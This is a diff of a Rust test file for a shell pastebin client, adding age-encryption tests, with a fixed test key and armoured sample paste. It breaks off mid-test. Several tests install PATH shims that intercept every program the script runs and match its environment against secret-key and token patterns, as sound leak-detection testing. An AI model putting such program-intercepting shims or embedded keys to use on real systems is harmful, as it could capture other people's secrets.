@@ -1,7 +1,8 @@
 //! The command line client, `client/scrip`, run with `sh` against a test
 //! server on 127.0.0.1, with HOME and XDG_STATE_HOME in a temporary folder.
 //! A test that runs the script skips itself, with a line on stderr, when `sh`
-//! or `curl` is not on the PATH. One that is there and fails fails the test.
+//! or `curl` is not on the PATH, and a test of encrypted pastes also when
+//! `age` or `age-keygen` is not. One that is there and fails fails the test.
 #![cfg(unix)]
 
 mod support;
@@ -13,8 +14,8 @@ use std::net::{TcpListener, TcpStream};
 use std::os::unix::fs::PermissionsExt;
 use std::path::{Path, PathBuf};
 use std::process::{Child, Command, Output, Stdio};
-use std::sync::atomic::{AtomicBool, AtomicUsize, Ordering};
-use std::sync::Arc;
+use std::sync::atomic::{AtomicBool, Ordering};
+use std::sync::{Arc, Mutex};
 use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
 
 use support::{far, get, request, serve, TestServer};
@@ -22,12 +23,90 @@ use support::{far, get, request, serve, TestServer};
 const SCRIPT: &str = include_str!("../client/scrip");
 const SCRIPT_PATH: &str = concat!(env!("CARGO_MANIFEST_DIR"), "/client/scrip");
 const TOKEN: &str = "0123456789abcdef0123456789abcdef";
+const ARMOUR: &[u8] = b"-----BEGIN AGE ENCRYPTED FILE-----\n";
+
+/// Every program the script runs, builtins of most shells included.
+const TOOLS: [&str; 18] = [
+    "curl",
+    "sed",
+    "cat",
+    "head",
+    "tr",
+    "date",
+    "mkdir",
+    "chmod",
+    "mv",
+    "rm",
+    "rmdir",
+    "sleep",
+    "printf",
+    "grep",
+    "kill",
+    "uname",
+    "age",
+    "age-keygen",
+];
+
+/// A paste that age 1.4.0 made with a post-quantum key, and that key, for
+/// the one case the tests cannot make at run time: a paste of a new age
+/// read with an old one. The key protects nothing else.
+const PQ_KEY: &str =
+    "AGE-SECRET-KEY-PQ-12E3XMZYS40YXWDKPH9NF8XJH6R0M3Q30M9Z0DX8CHQ5TKSNYUUXSNHF88R";
+const PQ_PLAIN: &[u8] = b"made by age 1.4.0 with a post-quantum key\n";
+const PQ_ARMOUR: &str = "\
+-----BEGIN AGE ENCRYPTED FILE-----
+YWdlLWVuY3J5cHRpb24ub3JnL3YxCi0+IG1sa2VtNzY4eDI1NTE5IE94dnVPemVh
+SjhndzJIbmgrNVdvckdJM1BMUWduWUEzWktsUEg2V1lUWENXQzZDNlhRRDNhYmR1
+RkZ0OUtMVVp5RFJBdzh4QkhPVGU4ZWYrUS9HTDM5aEVNV2tnWVhkVC9iWmJaUHZo
+NUJ1WmRWbkxra2oyL24zZGtCdGxYTkQxd0YvdXNXVXpKNFUxaysvMHVmVllHOWRq
+ZTRxM0VHK2VjMCtwdUZSZFMrVXJuTzlmN3paeHpUQktLb2Q3ZWxJT0FldTdKbTRq
+Z1JKOC90R0VYZjdtbytaWEV5QUFRWjNWN1NOYTNiNDFpYU5mTDRZVmtMUkJuOGRa
+N0dXYnFwamE3RU1rNk1CVHc4ZlpUeHhNb3UyNDYySW5kRUJLNm9WcEpmaHFJZTZ3
+QnNqZiswejBqOW0vNFFVbG5OTWVmV3IzM1o5NFJxV0p2cEJBY3hleWVTa3kycWli
+NGd5bGVuNk1kK0JvM3NLYnpHaHRraHVLNWpNQWZTcm1KZmtNaVpqN0xRc0N0Ylpw
+Z09JS3ROMlB6WUU4YklRK0lZcGVYSTg2bVM3aSswVTlqVk1CNkJtWklMS3V3U1dK
+UzVWdE5ZbWlOM1IyT1I4bzhYc3dMNkJrOG9EU20yRzQxNEYwOFgyVWlhVnJnNEJR
+a0NOcDRWVitMZENrSFBmOTdYVFNwdlFuWTZqcXVwZ3VoL1k5Q1FTRnEvZUEwbm1Q
+b1BkTGpBR3FlLzNZQnFQYmtxVHMwU0dhSGNsNGpDNklnd1lDNm11M1lRQi80eEdh
+RDRTSUZ5VzFSTXA2anFKdHYvWVlmSW1jdlYwOW5nQjl0ZzZjUHVOWHpMRDBFTDJ3
+UHYxTHNYU0pJQnEvUEhodWZLeC90a0xRZVd4R2hEb3VKSW1hMlcwdURGSEk2azFJ
+aGtEZkRaSTd1dmRjWHJSSlgxTG5SMmhYVTVLampxY2UxSzQ1QW04a0lxSGFqalJn
+ZVFLZmsza04rS1NTQXpFUXdZQjE5QU0wdE1hRUsxdFFKSjBnOHlTZ2dmdkdROE92
+RmhDaGV3TG11UFpsUjlxQVYyVGkzSDc3NTcxM1Q0MHhqQ0EzLzRSTVdvekh0QzI2
+NEVNbXRibjl3am1kQlN4WVQvbEd3Y09LZC9Rd0pZY0hxbGViOFBMSjh0WGdoaHg4
+bktiVVF0ZlFWdEJWSlpnTWNZajF3c2grNUNRWE9rWm10RUhXL20rT0FoaWdzUElX
+NDVCemgzRFdUazNMc2ltOVNsQUlNQnUxSkJjY0RkSzNpRXJSQlBEcVpVT2Z6UVZY
+a1hscFFKcDNZaDFYKzU5VDhhVjAyTXh0K05JbXc2R2Vibm9PMzNaUTlsV2E2eElN
+ZFBiZ3hnM3VSZldQNHNiUjdaaUNNSVJHbmdhTkgzZncydWxabExnajRSaVV0K2J2
+TUU5UUl1emxwTWxQaXBDUXpKcHp3TXFhV3RTaUJ2MitsUlpjaGVNYjU1YkRrbmgr
+cjgxVUJHN3lrVDh0dS9oZjNkQTRFRDNOQkZiVGU3RlplWFhOa1B3d2dwVHpZWlMw
+VjdzWkVxSnRuVXRHY3hveElFQ21WTG9LYXNkWUpwV09uSHIzSWNMcE9lVWxIYlIv
+dWR0Q0prbHd5cjhLc0FtVDNQeEFZQlljSUcrcVltMzNBSDZyUGVwODhWNEJ6NUlF
+N21HN3RFRkdtSkt3MU5WUm9NQ0FTdzdYbTVXT3BYL1RORHREYjRpbmxUa2p0dXoz
+clNlek43NTFXSWV2UnJ0MkJQS1ErbXlhaTd5b2dKMHZRaVFsSUNjRnhCVUV5QlJi
+bk1pVE9hS1FBMEpBL1RqcUExZEtEK1NndFRCbnRRYUdkTi9VT3RtQTJ2VjhmZm1C
+YWo0WkxSTUZLWXlTdEpQNTZMVFhrL09IQ0x2KzJzbmIxSW8vaFNpK0pjZGdQRk4z
+QXYvNkNmU0FURnZudmdVSy84ckRUUWZXVm5QNk5ia3dMVndXZDBMWHpoM2lmUQo0
+OHNVVDNaVy8xY2JrcWVGUFEvVncxYzhpK1FRSTczTlFNRStuTkF4Y0w4Ci0tLSBv
+NFF2eEt0QmVRbzF6Vzh1RzVEOVVFL2ZKKys0NGYyL0RhMzFmb0pBNitFCiujJ0NH
+PqyVr/3hKQlpXpFkbcbenzRweWlIOpw7od8AbSp3TPn1G26EtH7iDply4+N+P3Ec
+TRuo3lLDIbOUjJfPJ9v2f28RkWci
+-----END AGE ENCRYPTED FILE-----
+";
 
 /// Why the script cannot run here, if it cannot. Only a program that is not
 /// there counts: a curl that is there but broken fails the tests.
 fn missing_tool() -> Option<String> {
-    let probes: [(&str, &[&str]); 2] = [("sh", &["-c", "exit 0"]), ("curl", &["--version"])];
-    for (tool, args) in probes {
+    missing(&[("sh", &["-c", "exit 0"]), ("curl", &["--version"])])
+}
+
+/// The same for a test of encrypted pastes, which needs age too.
+fn missing_age() -> Option<String> {
+    missing_tool().or_else(|| missing(&[("age", &["--version"]), ("age-keygen", &["--version"])]))
+}
+
+fn missing(probes: &[(&str, &[&str])]) -> Option<String> {
+    for &(tool, args) in probes {
         let started = Command::new(tool)
             .args(args)
             .stdout(Stdio::null())
@@ -47,7 +126,16 @@ fn missing_tool() -> Option<String> {
 /// True when `test` cannot run here. The reason goes to stderr past the
 /// harness's capture, so that it shows in the log of a passing run too.
 fn skip(test: &str) -> bool {
-    let Some(why) = missing_tool() else {
+    skip_for(test, missing_tool())
+}
+
+/// The same for a test of encrypted pastes.
+fn skip_age(test: &str) -> bool {
+    skip_for(test, missing_age())
+}
+
+fn skip_for(test: &str, why: Option<String>) -> bool {
+    let Some(why) = why else {
         return false;
     };
     let _ = writeln!(std::io::stderr(), "skipping {test}: {why}");
@@ -127,9 +215,32 @@ impl User {
         text.as_bytes().to_vec()
     }
 
-    /// Starts `script` with sh, in a clean environment, with `input` on its
-    /// standard input.
-    fn spawn(&self, script: &Path, args: &[&str], input: &[u8]) -> Child {
+    /// A PATH with sh and the programs of TOOLS, less the ones in
+    /// `left_out`. Each program is a shim that runs it from the PATH of the
+    /// tests, where a program can be a wrapper that looks for the real one.
+    fn path_without(&self, left_out: &[&str]) -> OsString {
+        let bin = self.dir.path().join(format!("bin-{}", left_out.join("-")));
+        std::fs::create_dir(&bin).unwrap();
+        let path = std::env::var_os("PATH").unwrap_or_default();
+        std::os::unix::fs::symlink(which("sh", &path).unwrap(), bin.join("sh")).unwrap();
+        for tool in TOOLS {
+            if left_out.contains(&tool) || which(tool, &path).is_none() {
+                continue;
+            }
+            let shim = bin.join(tool);
+            let path = path.to_str().unwrap();
+            std::fs::write(
+                &shim,
+                format!("#!/bin/sh\nPATH='{path}'\nexec {tool} \"$@\"\n"),
+            )
+            .unwrap();
+            std::fs::set_permissions(&shim, Permissions::from_mode(0o755)).unwrap();
+        }
+        bin.into_os_string()
+    }
+
+    /// `script` with sh, in a clean environment.
+    fn command(&self, script: &Path, args: &[&str]) -> Command {
         let mut cmd = Command::new("sh");
         cmd.arg(script)
             .args(args)
@@ -146,7 +257,13 @@ impl User {
         if let Some(url) = &self.url {
             cmd.env("SCRIP_URL", url);
         }
-        let mut child = cmd.spawn().unwrap();
+        cmd
+    }
+
+    /// Starts `script` with sh, in a clean environment, with `input` on its
+    /// standard input.
+    fn spawn(&self, script: &Path, args: &[&str], input: &[u8]) -> Child {
+        let mut child = self.command(script, args).spawn().unwrap();
         // The script may exit without reading its input.
         let _ = child.stdin.take().unwrap().write_all(input);
         child
@@ -161,9 +278,9 @@ impl User {
     }
 }
 
-/// Waits for a run of the script and collects its output. A run that takes
-/// more than a minute is killed, so that a hang fails the test and not the
-/// whole CI job.
+/// Waits for a run of the script and collects its output, less the stdout
+/// that the test took. A run that takes more than a minute is killed, so
+/// that a hang fails the test and not the whole CI job.
 fn finish(mut child: Child) -> Output {
     let drain = |mut pipe: Box<dyn Read + Send>| {
         std::thread::spawn(move || {
@@ -172,7 +289,7 @@ fn finish(mut child: Child) -> Output {
             v
         })
     };
-    let stdout = drain(Box::new(child.stdout.take().unwrap()));
+    let stdout = child.stdout.take().map(|p| drain(Box::new(p)));
     let stderr = drain(Box::new(child.stderr.take().unwrap()));
     let deadline = Instant::now() + Duration::from_secs(60);
     let status = loop {
@@ -187,7 +304,7 @@ fn finish(mut child: Child) -> Output {
     };
     Output {
         status,
-        stdout: stdout.join().unwrap(),
+        stdout: stdout.map(|t| t.join().unwrap()).unwrap_or_default(),
         stderr: stderr.join().unwrap(),
     }
 }
@@ -223,6 +340,91 @@ fn raw(port: u16, slug: &str) -> (u16, Vec<u8>) {
     (st, body)
 }
 
+/// The line `-e` printed, split at `#` into the link and the key. It has to
+/// be all the run printed, on either stream.
+fn printed_link(o: &Output) -> (String, String) {
+    let line = printed_url(o);
+    let (url, key) = line
+        .split_once('#')
+        .unwrap_or_else(|| panic!("no key in {line:?}"));
+    assert!(is_key(key), "{line:?}");
+    (url.to_string(), key.to_string())
+}
+
+/// Whether `key` has the shape of a secret key of age-keygen, classic or
+/// post-quantum.
+fn is_key(key: &str) -> bool {
+    key.strip_prefix("AGE-SECRET-KEY-1")
+        .or_else(|| key.strip_prefix("AGE-SECRET-KEY-PQ-1"))
+        .is_some_and(|d| {
+            d.len() == 58
+                && d.bytes()
+                    .all(|b| b.is_ascii_digit() || b.is_ascii_uppercase())
+        })
+}
+
+/// A link the test server printed, with the server's real address.
+fn local(url: &str, port: u16) -> String {
+    let path = url
+        .strip_prefix("https://t.local")
+        .unwrap_or_else(|| panic!("{url:?}"));
+    format!("http://127.0.0.1:{port}{path}")
+}
+
+fn holds(hay: &[u8], needle: &[u8]) -> bool {
+    hay.windows(needle.len()).any(|w| w == needle)
+}
+
+/// The one line on stderr of a run that failed with exit code 1 and printed
+/// nothing on stdout.
+fn one_error(o: &Output) -> String {
+    assert_eq!(o.status.code(), Some(1), "stderr {:?}", text(&o.stderr));
+    assert!(o.stdout.is_empty(), "stdout {:?}", text(&o.stdout));
+    let err = text(&o.stderr);
+    let line = err.strip_suffix('\n').unwrap_or_else(|| panic!("{err:?}"));
+    assert!(
+        line.starts_with("scrip: ") && !line.contains('\n'),
+        "{err:?}"
+    );
+    line.to_string()
+}
+
+/// A new secret key from age-keygen.
+fn new_key() -> String {
+    let o = Command::new("age-keygen")
+        .stdin(Stdio::null())
+        .output()
+        .unwrap();
+    assert!(o.status.success(), "{o:?}");
+    let key = text(&o.stdout).lines().last().unwrap().to_string();
+    assert!(is_key(&key), "{key:?}");
+    key
+}
+
+/// What `age -d` makes of `armour`, with `key` on its standard input.
+fn age_decrypt(armour: &[u8], key: &str) -> Output {
+    let file = tempfile::NamedTempFile::new().unwrap();
+    std::fs::write(file.path(), armour).unwrap();
+    let mut child = Command::new("age")
+        .args(["-d", "-i", "-"])
+        .arg(file.path())
+        .stdin(Stdio::piped())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped())
+        .spawn()
+        .unwrap();
+    let mut stdin = child.stdin.take().unwrap();
+    stdin.write_all(format!("{key}\n").as_bytes()).unwrap();
+    drop(stdin);
+    child.wait_with_output().unwrap()
+}
+
+/// The first line of `age --version`.
+fn age_version() -> String {
+    let o = Command::new("age").arg("--version").output().unwrap();
+    text(&o.stdout).lines().next().unwrap_or("").to_string()
+}
+
 /// The token file as (slug, token, expiry) lines.
 fn lines(user: &User) -> Vec<(String, String, i64)> {
     let file = std::fs::read_to_string(user.tokens()).unwrap();
@@ -254,6 +456,23 @@ fn entries(dir: &Path) -> Vec<String> {
     names
 }
 
+/// This machine's name as the script puts it in the name of a run's folder.
+fn host() -> String {
+    let o = Command::new("uname").arg("-n").output().unwrap();
+    let name = text(&o.stdout).trim_end_matches('\n').to_string();
+    let fits = |b: u8| b.is_ascii_alphanumeric() || b"._-".contains(&b);
+    if !name.is_empty() && name.len() <= 64 && name.bytes().all(fits) {
+        name
+    } else {
+        "unknown".to_string()
+    }
+}
+
+/// The folder of the `-e` or `get` run with process ID `pid`.
+fn run_folder(user: &User, pid: u32) -> PathBuf {
+    user.folder().join(format!("run.{}.{pid}", host()))
+}
+
 fn now() -> i64 {
     SystemTime::now()
         .duration_since(UNIX_EPOCH)
@@ -270,36 +489,53 @@ fn which(tool: &str, path: &OsString) -> Option<PathBuf> {
 }
 
 /// A server on 127.0.0.1 that gives every request the same answer, for
-/// replies a real scrip never sends. Dropping it stops it.
+/// replies a real scrip never sends, and keeps the requests. Dropping it
+/// stops it.
 struct FakeServer {
     port: u16,
-    hits: Arc<AtomicUsize>,
+    requests: Arc<Mutex<Vec<Vec<u8>>>>,
     stop: Arc<AtomicBool>,
     thread: Option<std::thread::JoinHandle<()>>,
 }
 
 impl FakeServer {
     fn new(status: u16, body: Vec<u8>) -> FakeServer {
+        FakeServer::with_headers(status, "Content-Type: application/json\r\n", body)
+    }
+
+    /// `headers` holds whole header lines, each ending in CRLF.
+    fn with_headers(status: u16, headers: &str, body: Vec<u8>) -> FakeServer {
+        let mut reply = format!(
+            "HTTP/1.1 {status} Fake\r\n{headers}Content-Length: {}\r\nConnection: close\r\n\r\n",
+            body.len()
+        )
+        .into_bytes();
+        reply.extend_from_slice(&body);
+        FakeServer::verbatim(reply)
+    }
+
+    /// Answers with `reply` as it is, status line and headers included.
+    fn verbatim(reply: Vec<u8>) -> FakeServer {
         let listener = TcpListener::bind("127.0.0.1:0").unwrap();
         let port = listener.local_addr().unwrap().port();
-        let hits = Arc::new(AtomicUsize::new(0));
+        let requests = Arc::new(Mutex::new(Vec::new()));
         let stop = Arc::new(AtomicBool::new(false));
         let thread = std::thread::spawn({
-            let (hits, stop) = (hits.clone(), stop.clone());
+            let (requests, stop) = (requests.clone(), stop.clone());
             move || {
                 for conn in listener.incoming() {
                     if stop.load(Ordering::SeqCst) {
                         break;
                     }
                     if let Ok(mut conn) = conn {
-                        answer(&mut conn, status, &body, &hits);
+                        answer(&mut conn, &reply, &requests);
                     }
                 }
             }
         });
         FakeServer {
             port,
-            hits,
+            requests,
             stop,
             thread: Some(thread),
         }
@@ -309,9 +545,13 @@ impl FakeServer {
         format!("http://127.0.0.1:{}", self.port)
     }
 
-    /// How many requests arrived in full.
+    /// The requests that arrived in full, as they were sent.
+    fn requests(&self) -> Vec<Vec<u8>> {
+        self.requests.lock().unwrap().clone()
+    }
+
     fn hits(&self) -> usize {
-        self.hits.load(Ordering::SeqCst)
+        self.requests.lock().unwrap().len()
     }
 }
 
@@ -326,9 +566,9 @@ impl Drop for FakeServer {
     }
 }
 
-/// Reads a whole request, counts it, then answers it. The count comes
+/// Reads a whole request, keeps it, then answers it. The request is kept
 /// first, so it is in place before the client can see the answer.
-fn answer(conn: &mut TcpStream, status: u16, body: &[u8], hits: &AtomicUsize) {
+fn answer(conn: &mut TcpStream, reply: &[u8], requests: &Mutex<Vec<Vec<u8>>>) {
     let _ = conn.set_read_timeout(Some(Duration::from_secs(10)));
     let mut req = Vec::new();
     let mut chunk = [0u8; 4096];
@@ -353,14 +593,8 @@ fn answer(conn: &mut TcpStream, status: u16, body: &[u8], hits: &AtomicUsize) {
             _ => return,
         }
     }
-    hits.fetch_add(1, Ordering::SeqCst);
-    let head = format!(
-        "HTTP/1.1 {status} Fake\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n",
-        body.len()
-    );
-    let _ = conn
-        .write_all(head.as_bytes())
-        .and_then(|()| conn.write_all(body));
+    requests.lock().unwrap().push(req);
+    let _ = conn.write_all(reply);
 }
 
 /// A reply in the shape of the JSON reply to a paste, with these values.
@@ -702,11 +936,7 @@ async fn no_command_line_carries_a_token() {
     let log = user.dir.path().join("argv.log");
     let shims = user.dir.path().join("shims");
     std::fs::create_dir(&shims).unwrap();
-    let tools = [
-        "curl", "sed", "cat", "head", "tr", "date", "mkdir", "chmod", "mv", "rm", "rmdir", "sleep",
-        "printf",
-    ];
-    for tool in tools {
+    for tool in TOOLS {
         let Some(real) = which(tool, &user.path) else {
             continue;
         };
@@ -759,6 +989,264 @@ async fn no_command_line_carries_a_token() {
             "{token} on a command line:\n{argv}"
         );
     }
+
+    // The same for keys, over -e and over get with the link on standard
+    // input, one that works and one that keeps a burn paste.
+    if skip_age("no_command_line_carries_a_token, over -e and get") {
+        return;
+    }
+    let (url, key) = printed_link(&user.run(&["-e"], b"three\n"));
+    let (burn, _) = printed_link(&user.run(&["-e", "-b"], b"four\n"));
+    let link = format!("{}#{key}\n", local(&url, sv.port));
+    let o = user.run(&["get"], link.as_bytes());
+    assert_eq!(o.stdout, b"three\n", "{o:?}");
+    let link = format!("{}#{key}\n", local(&burn, sv.port));
+    assert_eq!(user.run(&["get"], link.as_bytes()).status.code(), Some(1));
+    assert!(user.folder().join("kept").exists());
+    let argv = std::fs::read_to_string(&log).unwrap();
+    for program in ["age ", "age-keygen ", "grep ", "uname "] {
+        assert!(
+            argv.lines().any(|a| a.starts_with(program)),
+            "no {program}in the log:\n{argv}"
+        );
+    }
+    for secret in ["AGE-SECRET-KEY-", &key, &slug_of(&url), &slug_of(&burn)] {
+        assert!(
+            !argv.contains(secret),
+            "{secret} on a command line:\n{argv}"
+        );
+    }
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn no_program_gets_the_key_in_its_environment() {
+    if skip_age("no_program_gets_the_key_in_its_environment") {
+        return;
+    }
+    let sv = server().await;
+    let mut user = User::new(sv.port);
+    // Every program the script runs goes through a shim that logs its name
+    // and whether its environment holds a key, yes or no. The environment
+    // itself goes nowhere.
+    let log = user.dir.path().join("env.log");
+    let shims = user.dir.path().join("shims");
+    std::fs::create_dir(&shims).unwrap();
+    for tool in TOOLS {
+        let Some(real) = which(tool, &user.path) else {
+            continue;
+        };
+        let shim = shims.join(tool);
+        std::fs::write(
+            &shim,
+            format!(
+                "#!/bin/sh\n\
+                 case \"$(export -p)\" in\n\
+                 *[Aa][Gg][Ee]-[Ss][Ee][Cc][Rr][Ee][Tt]-[Kk][Ee][Yy]-*) held=yes ;;\n\
+                 *) held=no ;;\n\
+                 esac\n\
+                 printf '%s %s\\n' {tool} \"$held\" >>'{}'\n\
+                 exec '{}' \"$@\"\n",
+                log.display(),
+                real.display()
+            ),
+        )
+        .unwrap();
+        std::fs::set_permissions(&shim, Permissions::from_mode(0o755)).unwrap();
+    }
+    let mut path = OsString::from(&shims);
+    path.push(":");
+    path.push(&user.path);
+    user.path = path;
+    // The user's environment holds the names the script gives the key and
+    // the link.
+    let run = |args: &[&str], input: &[u8]| {
+        let mut cmd = user.command(Path::new(SCRIPT_PATH), args);
+        for name in ["key", "made", "frag", "line", "bare"] {
+            cmd.env(name, "dummy");
+        }
+        let mut child = cmd.spawn().unwrap();
+        let _ = child.stdin.take().unwrap().write_all(input);
+        finish(child)
+    };
+    // The programs of one run include `want`, and none of them got a key.
+    // The log then starts afresh.
+    let check = |what: &str, want: &[&str]| {
+        let started = std::fs::read_to_string(&log).unwrap();
+        std::fs::remove_file(&log).unwrap();
+        for tool in want {
+            assert!(
+                started.lines().any(|l| l.split(' ').next() == Some(*tool)),
+                "{what}: no {tool} in the log:\n{started}"
+            );
+        }
+        for line in started.lines() {
+            let (tool, held) = line.split_once(' ').unwrap();
+            assert_eq!(held, "no", "{what}: {tool} got a key in its environment");
+        }
+    };
+
+    let (url, key) = printed_link(&run(&["-e"], b"between two people\n"));
+    check("-e", &["age-keygen", "age", "curl"]);
+    let link = format!("{}#{key}", local(&url, sv.port));
+    let o = run(&["get", &link], b"");
+    assert!(o.status.success() && o.stderr.is_empty(), "{o:?}");
+    assert_eq!(o.stdout, b"between two people\n");
+    check("get with the link as argument", &["curl", "age"]);
+    let o = run(&["get"], format!("{link}\n").as_bytes());
+    assert!(o.status.success() && o.stderr.is_empty(), "{o:?}");
+    assert_eq!(o.stdout, b"between two people\n");
+    check("get with the link on standard input", &["curl", "age"]);
+}
+
+#[test]
+fn no_program_gets_a_token_or_a_link_in_its_environment() {
+    // A slug and two delete tokens that nothing else in the environment or
+    // the paths of a run holds.
+    const SLUG: &str = "u7tq2ex9ot4ue6wz";
+    const PASTE_TOKEN: &str = "e7d3c9b1a5f2e8d4c6b0a9f3e1d7c5b2";
+    const OTHER_TOKEN: &str = "5e0d8c2b7a1f9e3d6c4b8a2f0e5d9c1b";
+    if skip("no_program_gets_a_token_or_a_link_in_its_environment") {
+        return;
+    }
+    let mut user = User::new(0);
+    // The line of another paste, which every save carries over.
+    user.seed(&format!("keep1 {OTHER_TOKEN} {}\n", far()));
+    // One answer for the upload, the DELETE of rm and the GET of get.
+    let body = reply(&[
+        format!("https://t.local/{SLUG}"),
+        format!("https://t.local/raw/{SLUG}"),
+        PASTE_TOKEN.to_string(),
+        far().to_string(),
+    ]);
+    let fake = FakeServer::new(200, body.clone());
+    user.url = Some(fake.url());
+    // Every program the script runs goes through a shim that logs its name
+    // and whether its environment holds either token or the slug, yes or
+    // no. The environment itself goes nowhere.
+    let log = user.dir.path().join("env.log");
+    let shims = user.dir.path().join("shims");
+    std::fs::create_dir(&shims).unwrap();
+    for tool in TOOLS {
+        let Some(real) = which(tool, &user.path) else {
+            continue;
+        };
+        let shim = shims.join(tool);
+        std::fs::write(
+            &shim,
+            format!(
+                "#!/bin/sh\n\
+                 case \"$(export -p)\" in\n\
+                 *{PASTE_TOKEN}* | *{OTHER_TOKEN}* | *{SLUG}*) held=yes ;;\n\
+                 *) held=no ;;\n\
+                 esac\n\
+                 printf '%s %s\\n' {tool} \"$held\" >>'{}'\n\
+                 exec '{}' \"$@\"\n",
+                log.display(),
+                real.display()
+            ),
+        )
+        .unwrap();
+        std::fs::set_permissions(&shim, Permissions::from_mode(0o755)).unwrap();
+    }
+    let mut path = OsString::from(&shims);
+    path.push(":");
+    path.push(&user.path);
+    user.path = path;
+    // The user's environment holds every name the script unsets.
+    let run = |args: &[&str], input: &[u8]| {
+        let mut cmd = user.command(Path::new(SCRIPT_PATH), args);
+        for name in [
+            "key", "made", "frag", "line", "bare", "token", "unsaved", "kept", "url", "slug",
+            "out", "reply", "fields", "to", "s", "t", "e", "rest",
+        ] {
+            cmd.env(name, "dummy");
+        }
+        let mut child = cmd.spawn().unwrap();
+        let _ = child.stdin.take().unwrap().write_all(input);
+        finish(child)
+    };
+    // A tool that sh runs itself, as mksh runs cat, starts no program, so no
+    // shim sees it.
+    let builtin = |tool: &str| {
+        let o = Command::new("sh")
+            .args(["-c", "command -v \"$1\"", "sh", tool])
+            .output()
+            .unwrap();
+        text(&o.stdout) == format!("{tool}\n")
+    };
+    // The programs of one run include `want`, less the builtins of sh. Names
+    // the ones that got a token or the slug, if any, and starts the log
+    // afresh.
+    let check = |what: &str, want: &[&str]| {
+        let started = std::fs::read_to_string(&log).unwrap();
+        std::fs::remove_file(&log).unwrap();
+        for tool in want {
+            assert!(
+                started.lines().any(|l| l.split(' ').next() == Some(*tool)) || builtin(tool),
+                "{what}: no {tool} in the log:\n{started}"
+            );
+        }
+        let got: Vec<&str> = started.lines().filter(|l| !l.ends_with(" no")).collect();
+        (!got.is_empty()).then(|| format!("{what}: {}", got.join(", ")))
+    };
+    let mut leaks = Vec::new();
+
+    let url = printed_url(&run(&[], b"a paste\n"));
+    assert_eq!(url, format!("https://t.local/{SLUG}"));
+    leaks.extend(check(
+        "a paste from standard input",
+        &["curl", "sed", "cat", "date", "mkdir", "mv", "rmdir"],
+    ));
+    let o = run(&["rm", &url], b"");
+    assert!(o.status.success() && o.stderr.is_empty(), "{o:?}");
+    assert_eq!(slugs(&user), ["keep1"]);
+    leaks.extend(check(
+        "rm",
+        &["curl", "date", "mkdir", "cat", "mv", "rmdir"],
+    ));
+    let link = format!("{}/{SLUG}", fake.url());
+    let o = run(&["get", &link], b"");
+    assert!(o.status.success() && o.stderr.is_empty(), "{o:?}");
+    assert_eq!(o.stdout, body);
+    leaks.extend(check(
+        "get with the link as argument",
+        &["curl", "head", "grep", "cat"],
+    ));
+    let o = run(&["get"], format!("{link}\n").as_bytes());
+    assert!(o.status.success() && o.stderr.is_empty(), "{o:?}");
+    assert_eq!(o.stdout, body);
+    leaks.extend(check(
+        "get with the link on standard input",
+        &["curl", "head", "grep", "cat"],
+    ));
+
+    if !skip_age("no_program_gets_a_token_or_a_link_in_its_environment, over -e and keep") {
+        let (url, _) = printed_link(&run(&["-e"], b"between two people\n"));
+        assert_eq!(url, format!("https://t.local/{SLUG}"));
+        leaks.extend(check("-e", &["age-keygen", "age", "curl"]));
+        // The armour that -e sent comes back as a burn paste under the same
+        // slug, for a link with a valid key that does not fit. age fails,
+        // and scrip keeps the armour.
+        let sent = fake.requests().pop().unwrap();
+        let start = sent.windows(4).position(|w| w == b"\r\n\r\n").unwrap() + 4;
+        let armour = sent[start..].to_vec();
+        assert!(armour.starts_with(ARMOUR), "{}", text(&armour));
+        let burn = FakeServer::with_headers(200, "X-Scrip-Burn: 1\r\n", armour.clone());
+        let link = format!("{}/{SLUG}#{}", burn.url(), new_key());
+        let o = run(&["get", &link], b"");
+        assert_eq!(o.status.code(), Some(1), "{o:?}");
+        let kept = user.folder().join(format!("kept/{SLUG}.age"));
+        assert_eq!(std::fs::read(&kept).unwrap(), armour);
+        leaks.extend(check(
+            "get of a burn paste that scrip keeps",
+            &["curl", "age", "mkdir", "cat"],
+        ));
+    }
+    assert!(
+        leaks.is_empty(),
+        "a token or the slug reached the environment of\n{}",
+        leaks.join("\n")
+    );
 }
 
 #[tokio::test(flavor = "multi_thread")]
@@ -999,15 +1487,26 @@ async fn usage_and_refused_arguments() {
     assert!(o.stderr.is_empty());
     let help = text(&o.stdout);
     assert!(
-        help.starts_with("usage: scrip [-t TTL] [-b] [file]\n"),
+        help.starts_with(
+            "usage: scrip [-e] [-t TTL] [-b] [file]\n       scrip rm URL-or-slug\n       scrip get [link]\n"
+        ),
         "{help}"
     );
-    assert!(
-        help.contains("Set SCRIP_URL to the address of the scrip server."),
-        "{help}"
-    );
+    for line in [
+        "Set SCRIP_URL to the address of the scrip server.",
+        "  -e      encrypt with age, and put the key in the link after #\n",
+        "Whoever has the whole link of an encrypted paste can read it.",
+    ] {
+        assert!(help.contains(line), "{help}");
+    }
 
-    for args in [&["-x"][..], &["a", "b"], &["rm"], &["rm", "a", "b"]] {
+    for args in [
+        &["-x"][..],
+        &["a", "b"],
+        &["rm"],
+        &["rm", "a", "b"],
+        &["get", "a", "b"],
+    ] {
         let o = user.run(args, b"");
         assert_eq!(o.status.code(), Some(2), "{args:?}");
         assert!(o.stdout.is_empty(), "{args:?}");
@@ -1077,4 +1576,863 @@ async fn the_served_client_pastes_to_its_own_server_by_default() {
     let o = user.run_script(&script, &["rm", &url], b"");
     assert!(o.status.success(), "{}", text(&o.stderr));
     assert_eq!(raw(target.port, &slug_of(&url)).0, 404);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn e_encrypts_and_get_decrypts_with_the_key_in_the_link() {
+    if skip_age("e_encrypts_and_get_decrypts_with_the_key_in_the_link") {
+        return;
+    }
+    let sv = server().await;
+    let user = User::new(sv.port);
+    let words = b"fn main() {}\nand no newline at the end".to_vec();
+    let bytes: Vec<u8> = (0..=255).collect();
+    let file = user.file("main.rs", &words);
+    let cases: [(&[&str], &[u8], &[u8]); 3] = [
+        (&["-e", &file], b"", &words),
+        (&["-e"], &words, &words),
+        (&["-e"], &bytes, &bytes),
+    ];
+    for (args, input, plain) in cases {
+        let (url, key) = printed_link(&user.run(args, input));
+        let (st, armour) = raw(sv.port, &slug_of(&url));
+        assert_eq!(st, 200, "{args:?}");
